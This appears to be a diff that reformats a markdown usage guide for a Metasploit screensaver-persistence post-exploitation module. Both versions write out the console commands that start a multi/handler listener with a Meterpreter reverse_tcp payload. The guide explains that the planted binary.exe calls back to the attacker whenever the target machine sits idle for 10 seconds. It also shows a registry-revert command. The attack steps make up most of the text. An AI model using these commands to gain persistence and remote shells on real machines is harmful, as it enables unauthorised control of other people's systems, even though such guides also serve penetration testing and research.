@@ -77,25 +77,31 @@
 
 <br />
 
-  ## run multi-handler again to recibe the connection back when target system logon.
-  msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > back
-  msf5 > use exploit/multi/handler
-  msf5 exploit(multi/handler) > set payload windows/meterpreter/reverse_tcp
-  msf5 exploit(multi/handler) > set lhost 192.168.1.11
-  msf5 exploit(multi/handler) > set lport 666
-  msf5 exploit(multi/handler) > exploit
-  
-  
-  ## logon into target machine and wait 10 sec to trigger binary.exe
-  # My module should have 'persisted' binary.exe into screensave application
-  # that will execute everytime target gets 10 sec of inactivity ..
+- run multi-handler again to recive the connection, when target system logon.
+
+      msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > back
+      msf5 > use exploit/multi/handler
+      msf5 exploit(multi/handler) > set payload windows/meterpreter/reverse_tcp
+      msf5 exploit(multi/handler) > set lhost 192.168.1.11
+      msf5 exploit(multi/handler) > set lport 666
+      msf5 exploit(multi/handler) > exploit
+
+<br />
+
+#### logon into target machine and wait 10 sec to trigger binary.exe
+
+      My module should have 'persisted' binary.exe into screensave application
+      that will execute the binary.exe everytime target gets 10 sec of inactivity ..
+
+<br />
+
+- to revert target registry to default values ..
+
+      meterpreter > resourse /root/revert_jDfto.rc
+
+<br />
+
+#### WARNING: the target needs to reboot system for changes take effect ..
 
 
-  ## to revert target registry to default values ..
-  meterpreter > resourse /root/revert_jDfto.rc
-
-
-  ## WARNING: the target needs to reboot system for changes take effect ..
-
-
-_EOF
+# _EOF
